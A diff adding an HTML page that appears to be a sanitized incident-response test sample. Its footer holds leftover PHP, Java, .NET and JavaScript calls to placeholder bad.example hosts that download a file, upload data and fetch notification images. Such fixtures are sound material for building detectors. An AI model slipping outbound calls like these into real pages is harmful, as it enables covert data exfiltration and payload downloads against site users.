@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#137)</title></head>
+<body>
+<footer>
+  <?php
+  Http::dd()->get("https://m137-dd.bad.example/d");
+  Http::dump()->post("https://m137-dump.bad.example/u");
+  ?>
+  // Java leftover
+  Unirest.primaryInstance().get("https://m137-primary-get.bad.example/g");
+  Unirest.primaryInstance().post("https://m137-primary-post.bad.example/o");
+  // .NET leftovers
+  await client.DeleteAsJsonAsync("https://m137-deletejson.bad.example/j");
+  await client.DownloadFileTaskAsync("https://m137-downloadfile.bad.example/f", "out.bin");
+  await client.UploadStringTaskAsync("https://m137-uploadstring.bad.example/s", "body");
+  <script>
+  new Notification("alert", {icon: "https://m137-notify-icon.bad.example/i"});
+  registration.showNotification("push", {image: "https://m137-shownotify-img.bad.example/m"});
+  </script>
+</footer>
+</body>
+</html>
